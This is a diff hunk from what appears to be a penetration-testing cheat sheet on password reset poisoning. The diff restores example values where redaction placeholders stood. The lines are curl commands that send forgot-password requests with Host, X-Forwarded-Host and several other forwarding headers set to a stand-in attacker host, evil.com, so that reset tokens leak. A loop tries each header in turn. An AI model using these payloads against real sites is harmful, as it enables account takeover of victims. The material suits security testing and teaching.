@@ -53,25 +53,25 @@ curl -H "Host: localhost" http://target.com/ -v
 # The reset link may use the Host header value in the URL
 curl -X POST http://target.com/forgot-password \
   -H "Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=victim@target.com"
 # If reset email contains: http://evil.com/reset?token=xxx
 # Attacker receives the token when victim clicks the link
 
 # Try X-Forwarded-Host for password reset poisoning
 curl -X POST http://target.com/forgot-password \
   -H "X-Forwarded-Host: evil.com" \
-  -d "email=<EMAIL-REDACTED>"
+  -d "email=victim@target.com"
 
 # Port-based injection in reset URL
 curl -X POST http://target.com/forgot-password \
-  -H "Host: target.com:<EMAIL-REDACTED>" \
-  -d "email=<EMAIL-REDACTED>"
+  -H "Host: target.com:80@evil.com" \
+  -d "email=victim@target.com"
 
 # Test with various forwarding headers
 for header in "X-Forwarded-Host" "X-Host" "X-Original-URL" "X-Rewrite-URL" "X-Forwarded-Server" "Forwarded"; do
   curl -X POST http://target.com/forgot-password \
     -H "$header: evil.com" \
-    -d "email=<EMAIL-REDACTED>"
+    -d "email=victim@target.com"
   echo "Tested: $header"
 done
 ```
